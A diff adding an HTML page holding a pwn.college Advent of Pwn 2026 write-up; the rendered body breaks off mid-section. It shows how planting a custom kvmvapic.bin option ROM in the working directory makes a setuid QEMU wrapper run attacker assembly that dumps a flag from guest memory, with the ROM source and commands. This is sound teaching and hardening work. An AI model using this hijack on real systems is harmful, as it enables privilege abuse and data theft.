@@ -1,0 +1,256 @@
+<!doctype html><html lang=en dir=auto><head><meta charset=utf-8><meta http-equiv=X-UA-Compatible content="IE=edge"><meta name=viewport content="width=device-width,initial-scale=1,shrink-to-fit=no"><meta name=robots content="index, follow"><title>An Elf's Current Workbench | CyFun</title><meta name=keywords content="ctf,pwn.college,advent-of-pwn,writeup,qemu,option-rom,bios,setuid,real-mode"><meta name=description content="Advent of Pwn 2026 day 2: An Elf's Current Workbench, a pwn.college writeup."><meta name=author content="Sachin Kumar"><link rel=canonical href=https://cyfun.dev/writeups/pwn-college/advent-of-pwn-2026/day-02-an-elfs-current-workbench/><link crossorigin=anonymous href=/assets/css/stylesheet.be2f85b7f5725fd4729759debe09640e45482c80ae6550cdf075074045002e92.css integrity="sha256-vi+Ft/VyX9Ryl1nevglkDkVILICuZVDN8HUHQEUALpI=" rel="preload stylesheet" as=style><link rel=icon href=https://cyfun.dev/favicon.ico><link rel=icon type=image/png sizes=16x16 href=https://cyfun.dev/favicon-16x16.png><link rel=icon type=image/png sizes=32x32 href=https://cyfun.dev/favicon-32x32.png><link rel=apple-touch-icon href=https://cyfun.dev/apple-touch-icon.png><link rel=mask-icon href=https://cyfun.dev/safari-pinned-tab.svg><meta name=theme-color content="#2e2e33"><meta name=msapplication-TileColor content="#2e2e33"><link rel=alternate hreflang=en href=https://cyfun.dev/writeups/pwn-college/advent-of-pwn-2026/day-02-an-elfs-current-workbench/><noscript><style>#theme-toggle,.top-link{display:none}</style><style>@media(prefers-color-scheme:dark){:root{--theme:rgb(29,30,32);--entry:rgb(46,46,51);--primary:rgb(218,218,219);--secondary:rgb(155,156,157);--tertiary:rgb(65,66,68);--content:rgb(196,196,197);--code-block-bg:rgb(46,46,51);--code-bg:rgb(55,56,62);--border:rgb(51,51,51)}.list{background:var(--theme)}.list:not(.dark)::-webkit-scrollbar-track{background:0 0}.list:not(.dark)::-webkit-scrollbar-thumb{border-color:var(--theme)}}</style></noscript><link rel=preconnect href=https://fonts.googleapis.com><link rel=preconnect href=https://fonts.gstatic.com crossorigin><link rel=stylesheet href="https://fonts.googleapis.com/css2?family=Newsreader:ital,wght@0,400..600;1,400&family=JetBrains+Mono:wght@400&display=swap"><meta property="og:title" content="An Elf's Current Workbench"><meta property="og:description" content="Advent of Pwn 2026 day 2: An Elf's Current Workbench, a pwn.college writeup."><meta property="og:type" content="article"><meta property="og:url" content="https://cyfun.dev/writeups/pwn-college/advent-of-pwn-2026/day-02-an-elfs-current-workbench/"><meta property="article:section" content="writeups"><meta property="article:published_time" content="2026-12-02T12:00:00+00:00"><meta property="article:modified_time" content="2026-12-12T09:31:22+05:30"><meta name=twitter:card content="summary"><meta name=twitter:title content="An Elf's Current Workbench"><meta name=twitter:description content="Advent of Pwn 2026 day 2: An Elf's Current Workbench, a pwn.college writeup."><script type=application/ld+json>{"@context":"https://schema.org","@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Writeups","item":"https://cyfun.dev/writeups/"},{"@type":"ListItem","position":2,"name":"pwn.college","item":"https://cyfun.dev/writeups/pwn-college/"},{"@type":"ListItem","position":3,"name":"Advent of Pwn 2026","item":"https://cyfun.dev/writeups/pwn-college/advent-of-pwn-2026/"},{"@type":"ListItem","position":4,"name":"An Elf's Current Workbench","item":"https://cyfun.dev/writeups/pwn-college/advent-of-pwn-2026/day-02-an-elfs-current-workbench/"}]}</script><script type=application/ld+json>{"@context":"https://schema.org","@type":"BlogPosting","headline":"An Elf's Current Workbench","name":"An Elf\u0027s Current Workbench","description":"Advent of Pwn 2026 day 2: An Elf's Current Workbench, a pwn.college writeup.","keywords":["ctf","pwn.college","advent-of-pwn","writeup","qemu","option-rom","bios","setuid","real-mode"],"articleBody":" “before the floppy even clicked, the machine tried to access some strange instructions no elf remembered leaving on the workbench. Wait—has it really always done that?”\nThe short version You get a QEMU machine that boots a 512-byte floppy and draws a twinkling Christmas tree over serial. The floppy is root-owned and read-only. The QEMU command line is baked into a setuid script you can’t edit. There is nothing to type at. The bootloader never reads serial input.\nSo at first glance you control absolutely nothing.\nExcept the flag is sitting in guest RAM at 1 MiB, and before the floppy ever runs, QEMU loads an option ROM called kvmvapic.bin and the BIOS executes it. QEMU finds that file by relative path first. So you drop your own kvmvapic.bin in whatever directory you launch from, and the machine runs your code before it runs Santa’s.\nMine enables A20, reads 0xFFFF:0x0010, and spits it at the serial port.\nRoot cause: qemu_find_file() tries the bare filename against the current working directory before it searches the system firmware paths, so an unprivileged caller picks the option ROM that a setuid QEMU executes.\nWhat you actually get: a setuid QEMU with a frozen command line /challenge/boot is setuid root, and it’s four lines:\n1 2 3 4 5 6 7 #!/usr/bin/exec-suid -- /bin/bash -p exec /usr/bin/qemu-system-x86_64 \\ -machine pc,accel=kvm:tcg -smp 1 -m 128M \\ -no-user-config -nodefaults -display none -monitor none -nic none \\ -serial stdio -no-reboot \\ -drive file=/challenge/boot.img,if=floppy,format=raw,readonly=on \\ -device loader,file=/flag,addr=0x100000,force-raw=on Read the last line twice. -device loader,file=/flag,addr=0x100000 tells QEMU to copy the flag file straight into guest physical memory at 1 MiB before the CPU starts. Not a disk, not a device, just bytes in RAM, placed there by a root process.\nSo the flag is in the machine from the very first instruction. The whole challenge is getting the machine to read address 0x100000 and say it out loud.\nAnd look at what’s locked down. No \"$@\", so you can’t add arguments. -monitor none, so no monitor. -nic none, no network. -no-user-config, so /etc/qemu and ~/.config/qemu are out, which is itself a tell that config files were on the author’s mind. The floppy is readonly=on and root-owned 644:\n1 2 -rwsr-xr-x 1 root root 350 Dec 1 23:40 boot -rw-r--r-- 1 root root 512 Dec 2 23:52 boot.img I spent a while trying to find a way in through the bootloader itself before accepting there wasn’t one.\nThe floppy is a dead end (but read it anyway) 512 bytes, and it’s a neat little program. It sets up serial through int 0x14, seeds a PRNG from the RTC, draws a tree, then loops forever twinkling four lights:\n1 2 3 4 5 6 7 8 9 10 a:\t31 d2 xor dx,dx c:\tb8 e3 00 mov ax,0xe3 f:\tcd 14 int 0x14 11:\tb8 c0 07 mov ax,0x7c0 14:\t8e d8 mov ds,ax 16:\t30 e4 xor ah,ah 18:\tcd 1a int 0x1a 1a:\t31 ca xor dx,cx 1c:\t83 ca 01 or dx,0x1 1f:\t89 16 c6 01 mov WORD PTR ds:0x1c6,dx int 0x1a with ah=0 returns the RTC tick count, it gets folded into a seed at ds:0x1c6, and an xorshift at 0xc7 drives which light changes next. That’s the “at some benches the tree never lights up” flavour: the pattern depends on when you booted.\nI went looking for a bug in it, because “seeded from the clock” smells like something you can control by choosing your boot time. There isn’t one. I checked every index:\ndi walks 0x1c8..0x1cb and the loop bound at 0x81 is cmp di,0x1cc. Four lights, in range. The colour lookup is xlat off bx=0x1c2 with al forced into 0..3 by and al,0x3; inc al then dec al. Four-byte table at 0x1c2. In range. The string table read mov si,[bx+0x196] has bx = (di-0x1c8)*2, so 0,2,4,6. Four entries. In range. Every call/ret is balanced, and the stack at 0x7c00 grows away from the sector. No overflow, no stray jump. The bootloader is clean. Which was mildly annoying, because the hint clearly says the machine runs instructions nobody put there. I was just looking in the wrong place.\nLooking before the floppy, at what the BIOS runs first The hint says before the floppy even clicked. So stop reading the floppy and go see what runs before it. I ran my own QEMU with the same arguments and -d in_asm, then pulled out every distinct address that actually executed:\n1 qemu-system-x86_64 ... -d in_asm -D /tmp/trace.log Most of it is the boot sector at 0x7c00 and SeaBIOS up in 0x6ff…, but there’s this:\n1 2 3 4 5 6 7 8 9 10 11 12 0x000c0003: 06 pushw %es 0x000c0004: 0e pushw %cs 0x000c0005: 07 popw %es 0x000c0006: 31 c0 xorw %ax, %ax 0x000c0008: b9 00 10 movw $0x1000, %cx 0x000c000b: 8d 3e 00 03 leaw 0x300, %di 0x000c000f: fc cld 0x000c0010: f3 ab rep stosw %ax, %es:(%di) 0x000c0012: 07 popw %es 0x000c0013: b8 20 00 movw $0x20, %ax 0x000c0016: e7 7e outw %ax, $0x7e 0x000c0018: cb lretw 0xc0000 is the option ROM window. Something is there, the BIOS is far-calling it, and it runs before the floppy. That’s the “strange instructions no elf remembered leaving on the workbench”, and the answer to “has it really always done that?” is yes: every -machine pc guest does.\nAsk QEMU what it is:\n1 2 3 4 5 (qemu) info roms fw=genroms/kvmvapic.bin size=0x002400 name=\"kvmvapic.bin\" addr=\u003c16 hex\u003e size=0x040000 mem=rom name=\"bios-256k.bin\" ... addr=\u003c16 hex\u003e size=0x000039 mem=ram name=\"/tmp/fakeflag\" Two things in one output. kvmvapic.bin is the mystery ROM. QEMU adds it automatically for the pc machine, nothing on the command line asked for it. And the flag really is sitting at 0x100000 as plain RAM, and it’s still there after boot. I dumped it with xp /72c 0x100000 and read it back.\nHijacking the ROM: qemu_find_file() tries the bare path first So: can I choose that file?\n/usr/share/qemu/kvmvapic.bin is root-owned in a root-owned directory, so not by overwriting it. But QEMU’s qemu_find_file() tries the name as a plain path before it searches the firmware directories, and a plain path is resolved against the current working directory, which a setuid binary happily inherits from whoever launched it.\nMy first attempt was wrong. I read fw=genroms/kvmvapic.bin and made a genroms/ directory:\n1 2 3 $ mkdir -p genroms \u0026\u0026 cp rom.bin genroms/kvmvapic.bin (qemu) info roms fw=genroms/kvmvapic.bin size=0x002400 name=\"kvmvapic.bin\" Still 0x2400, 9216 bytes, the system file, not my 2048-byte one. The fw= string is the fw_cfg path, not the filename being looked up. rom_add_vga(\"kvmvapic.bin\") puts the file in the genroms fw_cfg directory, but the name handed to the file lookup is just kvmvapic.bin, no directory at all.\nDrop it in the cwd directly instead:\n1 2 3 $ cp rom.bin kvmvapic.bin (qemu) info roms fw=genroms/kvmvapic.bin size=0x000800 name=\"kvmvapic.bin\" 0x800. That’s mine. QEMU loaded my file out of the directory I happened to be standing in, and the BIOS is going to execute it.\nThe ROM: 0x55 0xAA, size in blocks, entry at offset 3, checksum zero An option ROM needs a 0x55 0xAA signature, its size in 512-byte blocks at offset 2, an entry point at offset 3 that the BIOS far-calls, and all its bytes summing to zero mod 256.\nThe only real subtlety is A20. At boot the A20 gate is off, so address line 20 is forced low and 0xFFFF:0x0010, which should be linear 0x100000, wraps around to 0x000000 and you read the interrupt vector table instead of the flag. One out to port 0x92 fixes it:\n1 2 3 4 5 6 7 8 9 10 11 12 13 14 15 16 17 18 db 0x55, 0xAA ; option ROM signature db 4 ; length in 512-byte blocks jmp short start ; BIOS far-calls offset 3 nop start: pusha push ds push es in al, 0x92 ; fast A20 gate, or 0xFFFF:0x0010 wraps to 0 or al, 2 out 0x92, al mov ax, 0xFFFF mov es, ax mov si, 0x0010 ; es:si -\u003e 0xFFFF0 + 0x10 = 0x100000 mov cx, 80 Then just walk it out to COM1, polling the line-status register so nothing gets dropped:\n1 2 3 4 5 6 7 8 9 10 11 12 13 14 15 putc: push ax push dx mov ah, al mov dx, 0x3FD .wait: in al, dx test al, 0x20 jz .wait mov dx, 0x3F8 mov al, ah out dx, al pop dx pop ax ret I went to the UART directly rather than int 0x14 because I didn’t want to depend on how far along the BIOS was when my ROM gets called. It also retfs cleanly at the end, so the tree still boots afterwards, which is a nice touch when you want to prove you didn’t just break the machine.\nBuild it, fix the header, stand in the right directory, go:\n1 2 3 4 5 6 7 8 9 10 11 $ cd ~/w2 \u0026\u0026 ls kvmvapic.bin $ /challenge/boot pwn.college{...} * /_\\ / \\ /_____\\ | Merry Christmas! Flag first, then the tree lights up as normal.\nRoot cause: the bug was in the plumbing, not the thing I was pointed at The bug isn’t in the thing you’re pointed at. The floppy is a complete, correct little program and I burned real time proving it. Everything interesting happens in the plumbing that nobody wrote down: a ROM QEMU adds on its own, loaded by a path lookup that prefers your working directory.\nTwo patterns worth keeping:\nSetuid plus relative paths is the whole bug. /challenge/boot is careful about its arguments: no \"$@\", -no-user-config, monitor and network off. But it never changes directory, and QEMU resolves a firmware name against the cwd before the system paths. Every hardening decision on that command line is undone by one inherited environment value. If you’re writing a setuid wrapper, the cwd is attacker-controlled input just like argv and the environment.\nRead what the emulator adds for you, not just what you asked for. -nodefaults and -nic none make it feel like a bare machine. It isn’t: info roms lists firmware you never requested, and any of it that gets executed is attack surface. Tracing with -d in_asm and diffing executed addresses against “where do I think code lives” found it in about a minute, after I’d spent much longer staring at a 512-byte boot sector that was fine.\nAnd the hint was accurate, which is the fun part: “before the floppy even clicked, the machine tried to access some strange instructions no elf remembered leaving on the workbench” is a precise description of the option ROM scan. “Has it really always done that?” Yes. It always has.\nFiles path what rom.asm the option ROM: A20 on, read 0xFFFF:0x0010, dump to COM1, return build.sh assembles it and fixes the size byte and checksum src/boot.sh /challenge/boot, the setuid QEMU wrapper src/boot.img the 512-byte Christmas-tree bootloader (a dead end, but a tidy one) To reproduce: ./build.sh, then cd into a directory containing the resulting kvmvapic.bin and run /challenge/boot.\n","wordCount":"1836","inLanguage":"en","datePublished":"2026-12-02T12:00:00Z","dateModified":"2026-12-12T09:31:22+05:30","author":{"@type":"Person","name":"s4ch"},"mainEntityOfPage":{"@type":"WebPage","@id":"https://cyfun.dev/writeups/pwn-college/advent-of-pwn-2026/day-02-an-elfs-current-workbench/"},"publisher":{"@type":"Person","name":"Sachin Kumar","alternateName":"cyfun","logo":{"@type":"ImageObject","url":"https://cyfun.dev/favicon.ico"}}}</script></head><body id=top><script>localStorage.getItem("pref-theme")==="dark"?document.body.classList.add("dark"):localStorage.getItem("pref-theme")==="light"?document.body.classList.remove("dark"):window.matchMedia("(prefers-color-scheme: dark)").matches&&document.body.classList.add("dark")</script><header class="header site-header"><nav class=site-nav aria-label=Main><a class=site-mark href=https://cyfun.dev/ accesskey=h title="CyFun (Alt + H)">CyFun</a><ul id=menu class=site-menu><li><a href=https://cyfun.dev/about/ title=About>About</a></li><li><a href=https://cyfun.dev/contact/ title=Contact>Contact</a></li><li><a href=https://cyfun.dev/research/ title=Research>Research</a></li><li><a href=https://cyfun.dev/blog/ title=Blog>Blog</a></li><li><a href=https://cyfun.dev/writeups/ title="Archive / CTF writeups">Archive / CTF writeups</a></li><li><button id=theme-toggle class=theme-toggle accesskey=t title="Toggle light and dark (Alt + T)" aria-label="Toggle light and dark">
+<svg id="moon" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><path d="M21 12.79A9 9 0 1111.21 3 7 7 0 0021 12.79z"/></svg>
+<svg id="sun" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><circle cx="12" cy="12" r="5"/><line x1="12" y1="1" x2="12" y2="3"/><line x1="12" y1="21" x2="12" y2="23"/><line x1="4.22" y1="4.22" x2="5.64" y2="5.64"/><line x1="18.36" y1="18.36" x2="19.78" y2="19.78"/><line x1="1" y1="12" x2="3" y2="12"/><line x1="21" y1="12" x2="23" y2="12"/><line x1="4.22" y1="19.78" x2="5.64" y2="18.36"/><line x1="18.36" y1="5.64" x2="19.78" y2="4.22"/></svg></button></li></ul></nav></header><main class=main><article class=post-single><header class=post-header><h1 class="post-title entry-hint-parent">An Elf's Current Workbench</h1><div class=post-description>Advent of Pwn 2026 day 2: An Elf's Current Workbench, a pwn.college writeup.</div><div class=post-meta><span title='2026-12-02 12:00:00 +0000 UTC'>December 2, 2026</span>&nbsp;·&nbsp;9 min&nbsp;·&nbsp;1836 words&nbsp;·&nbsp;
+<a href=https://cyfun.dev/tags/ctf/ class=post-tag title=ctf>ctf</a>
+,
+<a href=https://cyfun.dev/tags/pwn.college/ class=post-tag title=pwn.college>pwn.college</a>
+,
+<a href=https://cyfun.dev/tags/advent-of-pwn/ class=post-tag title=advent-of-pwn>advent-of-pwn</a>
+,
+<a href=https://cyfun.dev/tags/writeup/ class=post-tag title=writeup>writeup</a>
+,
+<a href=https://cyfun.dev/tags/qemu/ class=post-tag title=qemu>qemu</a>
+,
+<a href=https://cyfun.dev/tags/option-rom/ class=post-tag title=option-rom>option-rom</a>
+,
+<a href=https://cyfun.dev/tags/bios/ class=post-tag title=bios>bios</a>
+,
+<a href=https://cyfun.dev/tags/setuid/ class=post-tag title=setuid>setuid</a>
+,
+<a href=https://cyfun.dev/tags/real-mode/ class=post-tag title=real-mode>real-mode</a>
+&nbsp;·&nbsp;
+<a href=https://cyfun.dev/categories/writeups/ class=post-tag title=writeups>writeups</a></div></header><div class=toc><details open><summary accesskey=c title="(Alt + C)"><span class=details>Table of Contents</span></summary><div class=inner><ul><li><a href=#the-short-version aria-label="The short version">The short version</a></li><li><a href=#what-you-actually-get-a-setuid-qemu-with-a-frozen-command-line aria-label="What you actually get: a setuid QEMU with a frozen command line">What you actually get: a setuid QEMU with a frozen command line</a></li><li><a href=#the-floppy-is-a-dead-end-but-read-it-anyway aria-label="The floppy is a dead end (but read it anyway)">The floppy is a dead end (but read it anyway)</a></li><li><a href=#looking-before-the-floppy-at-what-the-bios-runs-first aria-label="Looking before the floppy, at what the BIOS runs first">Looking before the floppy, at what the BIOS runs first</a></li><li><a href=#hijacking-the-rom-qemu_find_file-tries-the-bare-path-first aria-label="Hijacking the ROM: qemu_find_file() tries the bare path first">Hijacking the ROM: qemu_find_file() tries the bare path first</a></li><li><a href=#the-rom-0x55-0xaa-size-in-blocks-entry-at-offset-3-checksum-zero aria-label="The ROM: 0x55 0xAA, size in blocks, entry at offset 3, checksum zero">The ROM: 0x55 0xAA, size in blocks, entry at offset 3, checksum zero</a></li><li><a href=#root-cause-the-bug-was-in-the-plumbing-not-the-thing-i-was-pointed-at aria-label="Root cause: the bug was in the plumbing, not the thing I was pointed at">Root cause: the bug was in the plumbing, not the thing I was pointed at</a></li><li><a href=#files aria-label=Files>Files</a></li></ul></div></details></div><div class=post-content><blockquote><p><em>&ldquo;before the floppy even clicked, the machine tried to access some strange instructions no elf
+remembered leaving on the workbench. Wait—has it really always done that?&rdquo;</em></p></blockquote><hr><h2 id=the-short-version>The short version<a hidden class=anchor aria-hidden=true href=#the-short-version>#</a></h2><p>You get a QEMU machine that boots a 512-byte floppy and draws a twinkling Christmas tree over
+serial. The floppy is root-owned and read-only. The QEMU command line is baked into a setuid
+script you can&rsquo;t edit. There is nothing to type at. The bootloader never reads serial input.</p><p>So at first glance you control absolutely nothing.</p><p>Except the flag is sitting in guest RAM at 1 MiB, and before the floppy ever runs, QEMU loads an
+option ROM called <code>kvmvapic.bin</code> and the BIOS executes it. QEMU finds that file by <em>relative
+path first</em>. So you drop your own <code>kvmvapic.bin</code> in whatever directory you launch from, and the
+machine runs your code before it runs Santa&rsquo;s.</p><p>Mine enables A20, reads 0xFFFF:0x0010, and spits it at the serial port.</p><p><strong>Root cause:</strong> <code>qemu_find_file()</code> tries the bare filename against the current working directory
+before it searches the system firmware paths, so an unprivileged caller picks the option ROM that
+a setuid QEMU executes.</p><hr><h2 id=what-you-actually-get-a-setuid-qemu-with-a-frozen-command-line>What you actually get: a setuid QEMU with a frozen command line<a hidden class=anchor aria-hidden=true href=#what-you-actually-get-a-setuid-qemu-with-a-frozen-command-line>#</a></h2><p><code>/challenge/boot</code> is setuid root, and it&rsquo;s four lines:</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span><span class=lnt>2
+</span><span class=lnt>3
+</span><span class=lnt>4
+</span><span class=lnt>5
+</span><span class=lnt>6
+</span><span class=lnt>7
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-sh data-lang=sh><span class=line><span class=cl><span class=cp>#!/usr/bin/exec-suid -- /bin/bash -p
+</span></span></span><span class=line><span class=cl><span class=nb>exec</span> /usr/bin/qemu-system-x86_64 <span class=se>\
+</span></span></span><span class=line><span class=cl>    -machine pc,accel<span class=o>=</span>kvm:tcg -smp <span class=m>1</span> -m 128M <span class=se>\
+</span></span></span><span class=line><span class=cl>    -no-user-config -nodefaults -display none -monitor none -nic none <span class=se>\
+</span></span></span><span class=line><span class=cl>    -serial stdio -no-reboot <span class=se>\
+</span></span></span><span class=line><span class=cl>    -drive <span class=nv>file</span><span class=o>=</span>/challenge/boot.img,if<span class=o>=</span>floppy,format<span class=o>=</span>raw,readonly<span class=o>=</span>on <span class=se>\
+</span></span></span><span class=line><span class=cl>    -device loader,file<span class=o>=</span>/flag,addr<span class=o>=</span>0x100000,force-raw<span class=o>=</span>on
+</span></span></code></pre></td></tr></table></div></div><p>Read the last line twice. <code>-device loader,file=/flag,addr=0x100000</code> tells QEMU to <strong>copy the flag
+file straight into guest physical memory at 1 MiB</strong> before the CPU starts. Not a disk, not a
+device, just bytes in RAM, placed there by a root process.</p><p>So the flag is in the machine from the very first instruction. The whole challenge is getting the
+machine to read address <code>0x100000</code> and say it out loud.</p><p>And look at what&rsquo;s locked down. No <code>"$@"</code>, so you can&rsquo;t add arguments. <code>-monitor none</code>, so no
+monitor. <code>-nic none</code>, no network. <code>-no-user-config</code>, so <code>/etc/qemu</code> and <code>~/.config/qemu</code> are out,
+which is itself a tell that config files were on the author&rsquo;s mind. The floppy is <code>readonly=on</code>
+and root-owned 644:</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span><span class=lnt>2
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-fallback data-lang=fallback><span class=line><span class=cl>-rwsr-xr-x 1 root root  350 Dec  1 23:40 boot
+</span></span><span class=line><span class=cl>-rw-r--r-- 1 root root  512 Dec  2 23:52 boot.img
+</span></span></code></pre></td></tr></table></div></div><p>I spent a while trying to find a way in through the bootloader itself before accepting there
+wasn&rsquo;t one.</p><hr><h2 id=the-floppy-is-a-dead-end-but-read-it-anyway>The floppy is a dead end (but read it anyway)<a hidden class=anchor aria-hidden=true href=#the-floppy-is-a-dead-end-but-read-it-anyway>#</a></h2><p>512 bytes, and it&rsquo;s a neat little program. It sets up serial through <code>int 0x14</code>, seeds a PRNG
+from the RTC, draws a tree, then loops forever twinkling four lights:</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt> 1
+</span><span class=lnt> 2
+</span><span class=lnt> 3
+</span><span class=lnt> 4
+</span><span class=lnt> 5
+</span><span class=lnt> 6
+</span><span class=lnt> 7
+</span><span class=lnt> 8
+</span><span class=lnt> 9
+</span><span class=lnt>10
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-fallback data-lang=fallback><span class=line><span class=cl>   a:	31 d2                	xor    dx,dx
+</span></span><span class=line><span class=cl>   c:	b8 e3 00             	mov    ax,0xe3
+</span></span><span class=line><span class=cl>   f:	cd 14                	int    0x14
+</span></span><span class=line><span class=cl>  11:	b8 c0 07             	mov    ax,0x7c0
+</span></span><span class=line><span class=cl>  14:	8e d8                	mov    ds,ax
+</span></span><span class=line><span class=cl>  16:	30 e4                	xor    ah,ah
+</span></span><span class=line><span class=cl>  18:	cd 1a                	int    0x1a
+</span></span><span class=line><span class=cl>  1a:	31 ca                	xor    dx,cx
+</span></span><span class=line><span class=cl>  1c:	83 ca 01             	or     dx,0x1
+</span></span><span class=line><span class=cl>  1f:	89 16 c6 01          	mov    WORD PTR ds:0x1c6,dx
+</span></span></code></pre></td></tr></table></div></div><p><code>int 0x1a</code> with <code>ah=0</code> returns the RTC tick count, it gets folded into a seed at <code>ds:0x1c6</code>, and
+an xorshift at <code>0xc7</code> drives which light changes next. That&rsquo;s the &ldquo;at some benches the tree never
+lights up&rdquo; flavour: the pattern depends on when you booted.</p><p>I went looking for a bug in it, because &ldquo;seeded from the clock&rdquo; smells like something you can
+control by choosing your boot time. There isn&rsquo;t one. I checked every index:</p><ul><li><code>di</code> walks <code>0x1c8..0x1cb</code> and the loop bound at <code>0x81</code> is <code>cmp di,0x1cc</code>. Four lights, in range.</li><li>The colour lookup is <code>xlat</code> off <code>bx=0x1c2</code> with <code>al</code> forced into <code>0..3</code> by <code>and al,0x3; inc al</code>
+then <code>dec al</code>. Four-byte table at <code>0x1c2</code>. In range.</li><li>The string table read <code>mov si,[bx+0x196]</code> has <code>bx = (di-0x1c8)*2</code>, so <code>0,2,4,6</code>. Four entries.
+In range.</li><li>Every <code>call</code>/<code>ret</code> is balanced, and the stack at <code>0x7c00</code> grows away from the sector.</li></ul><p>No overflow, no stray jump. The bootloader is clean. Which was mildly annoying, because the hint
+clearly says the machine runs instructions nobody put there. I was just looking in the wrong
+place.</p><hr><h2 id=looking-before-the-floppy-at-what-the-bios-runs-first>Looking before the floppy, at what the BIOS runs first<a hidden class=anchor aria-hidden=true href=#looking-before-the-floppy-at-what-the-bios-runs-first>#</a></h2><p>The hint says <em>before the floppy even clicked</em>. So stop reading the floppy and go see what runs
+before it. I ran my own QEMU with the same arguments and <code>-d in_asm</code>, then pulled out every
+distinct address that actually executed:</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-sh data-lang=sh><span class=line><span class=cl>qemu-system-x86_64 ... -d in_asm -D /tmp/trace.log
+</span></span></code></pre></td></tr></table></div></div><p>Most of it is the boot sector at <code>0x7c00</code> and SeaBIOS up in <code>0x6ff…</code>, but there&rsquo;s this:</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt> 1
+</span><span class=lnt> 2
+</span><span class=lnt> 3
+</span><span class=lnt> 4
+</span><span class=lnt> 5
+</span><span class=lnt> 6
+</span><span class=lnt> 7
+</span><span class=lnt> 8
+</span><span class=lnt> 9
+</span><span class=lnt>10
+</span><span class=lnt>11
+</span><span class=lnt>12
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-fallback data-lang=fallback><span class=line><span class=cl>0x000c0003:  06                       pushw    %es
+</span></span><span class=line><span class=cl>0x000c0004:  0e                       pushw    %cs
+</span></span><span class=line><span class=cl>0x000c0005:  07                       popw     %es
+</span></span><span class=line><span class=cl>0x000c0006:  31 c0                    xorw     %ax, %ax
+</span></span><span class=line><span class=cl>0x000c0008:  b9 00 10                 movw     $0x1000, %cx
+</span></span><span class=line><span class=cl>0x000c000b:  8d 3e 00 03              leaw     0x300, %di
+</span></span><span class=line><span class=cl>0x000c000f:  fc                       cld      
+</span></span><span class=line><span class=cl>0x000c0010:  f3 ab                    rep stosw %ax, %es:(%di)
+</span></span><span class=line><span class=cl>0x000c0012:  07                       popw     %es
+</span></span><span class=line><span class=cl>0x000c0013:  b8 20 00                 movw     $0x20, %ax
+</span></span><span class=line><span class=cl>0x000c0016:  e7 7e                    outw     %ax, $0x7e
+</span></span><span class=line><span class=cl>0x000c0018:  cb                       lretw    
+</span></span></code></pre></td></tr></table></div></div><p><code>0xc0000</code> is the option ROM window. Something is there, the BIOS is far-calling it, and it runs
+<em>before</em> the floppy. That&rsquo;s the &ldquo;strange instructions no elf remembered leaving on the
+workbench&rdquo;, and the answer to &ldquo;has it really always done that?&rdquo; is yes: every <code>-machine pc</code>
+guest does.</p><p>Ask QEMU what it is:</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span><span class=lnt>2
+</span><span class=lnt>3
+</span><span class=lnt>4
+</span><span class=lnt>5
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-fallback data-lang=fallback><span class=line><span class=cl>(qemu) info roms
+</span></span><span class=line><span class=cl>fw=genroms/kvmvapic.bin size=0x002400 name=&#34;kvmvapic.bin&#34;
+</span></span><span class=line><span class=cl>addr=&lt;16 hex&gt; size=0x040000 mem=rom name=&#34;bios-256k.bin&#34;
+</span></span><span class=line><span class=cl>...
+</span></span><span class=line><span class=cl>addr=&lt;16 hex&gt; size=0x000039 mem=ram name=&#34;/tmp/fakeflag&#34;
+</span></span></code></pre></td></tr></table></div></div><p>Two things in one output. <code>kvmvapic.bin</code> is the mystery ROM. QEMU adds it automatically for the
+<code>pc</code> machine, nothing on the command line asked for it. And the flag really is sitting at
+<code>0x100000</code> as plain RAM, and it&rsquo;s <strong>still there after boot</strong>. I dumped it with <code>xp /72c 0x100000</code>
+and read it back.</p><hr><h2 id=hijacking-the-rom-qemu_find_file-tries-the-bare-path-first>Hijacking the ROM: qemu_find_file() tries the bare path first<a hidden class=anchor aria-hidden=true href=#hijacking-the-rom-qemu_find_file-tries-the-bare-path-first>#</a></h2><p>So: can I choose that file?</p><p><code>/usr/share/qemu/kvmvapic.bin</code> is root-owned in a root-owned directory, so not by overwriting it.
+But QEMU&rsquo;s <code>qemu_find_file()</code> tries the name as a plain path before it searches the firmware
+directories, and a plain path is resolved against the <strong>current working directory</strong>, which a
+setuid binary happily inherits from whoever launched it.</p><p>My first attempt was wrong. I read <code>fw=genroms/kvmvapic.bin</code> and made a <code>genroms/</code> directory:</p><div class=highlight><div class=chroma><table class=lntable><tr><td class=lntd><pre tabindex=0 class=chroma><code><span class=lnt>1
+</span><span class=lnt>2
+</span><span class=lnt>3
+</span></code></pre></td><td class=lntd><pre tabindex=0 class=chroma><code class=language-fallback data-lang=fallback><span class=line><span class=cl>$ mkdir -p genroms &amp;&amp; cp rom.bin genroms/kvmvapic.bin
+</span></span><span class=line><span class=cl>(qemu) info roms
+</span></span><span class=line><span class=cl>fw=genroms/kvmvapic.bin size=0x002400 name=&#34;kvmvapic.bin&#34;
+</span></span></code></pre></td></tr></table></div></div><p>Still <code>0x2400</code>, 9216 bytes, the system file, not my 2048-byte one. The <code>fw=</code> string is the
+<strong>fw_cfg path</strong>, not the filename being looked up. <code>rom_add_vga("kvmvapic.bin")</code> puts the file in
+the <code>genroms</code> fw_cfg directory, but the name handed to the file lookup is just <code>kvmvapic.bin</code>,
